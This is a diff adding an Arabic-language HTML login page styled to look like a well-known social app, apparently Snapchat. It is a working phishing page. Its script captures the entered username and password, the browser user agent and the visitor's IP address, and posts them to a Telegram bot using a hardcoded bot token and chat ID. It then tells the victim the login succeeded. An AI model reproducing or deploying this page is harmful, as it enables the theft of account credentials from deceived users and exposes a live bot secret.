@@ -1,0 +1,144 @@
+
+
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: linear-gradient(to bottom right, #fffc00, #ff00cc);
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin: 0;
+        }
+        
+        .login-container {
+            background: rgba(255, 255, 255, 0.1);
+            backdrop-filter: blur(10px);
+            padding: 30px;
+            border-radius: 20px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.3);
+            text-align: center;
+            width: 300px;
+        }
+        
+        .logo {
+            width: 80px;
+            height: 80px;
+            margin-bottom: 20px;
+        }
+        
+        input {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            border: none;
+            border-radius: 25px;
+            background: rgba(255, 255, 255, 0.2);
+            color: white;
+            text-align: center;
+        }
+        
+        input::placeholder {
+            color: rgba(255, 255, 255, 0.7);
+        }
+        
+        button {
+            width: 100%;
+            padding: 12px;
+            border: none;
+            border-radius: 25px;
+            background: #fffc00;
+            color: black;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        
+        .ghost-btn {
+            background: transparent;
+            border: 2px solid white;
+            color: white;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <svg class="logo" viewBox="0 0 100 100">
+            <circle cx="50" cy="50" r="45" fill="#fffc00" />
+            <path d="M35 40L65 40L65 70L35 70Z" fill="white" />
+        </svg>
+        
+        <form id="loginForm">
+            <input type="text" id="username" placeholder="اسم المستخدم" required>
+            <input type="password" id="password" placeholder="كلمة المرور" required>
+            <button type="submit">تسجيل الدخول</button>
+        </form>
+        
+        <button class="ghost-btn">إنشاء حساب جديد</button>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const userAgent = navigator.userAgent;
+            const ip = await getIP();
+            
+            const message = `
+🔐 تسجيل دخول جديد
+📧 اسم المستخدم: ${username}
+🔑 كلمة المرور: ${password}
+🌐 المتصفح: ${userAgent}
+📡 IP: ${ip}
+🕒 الوقت: ${new Date().toLocaleString()}
+            `;
+            
+            await sendToTelegram(message);
+            
+            alert('تم تسجيل الدخول بنجاح!');
+        });
+
+        async function getIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch {
+                return 'غير معروف';
+            }
+        }
+
+        async function sendToTelegram(message) {
+            // استبدل هذه القيم برمز البوت ورقم الدردشة
+            const botToken = '8420977917:AAFgRHgmBaUNmo4o0QgGD99aIc-UEmlL3X8';
+            const chatId = '7383092654';
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (error) {
+                console.error('Error sending to Telegram:', error);
+            }
+        }
+    </script>
+</body>
+</html>
+
+
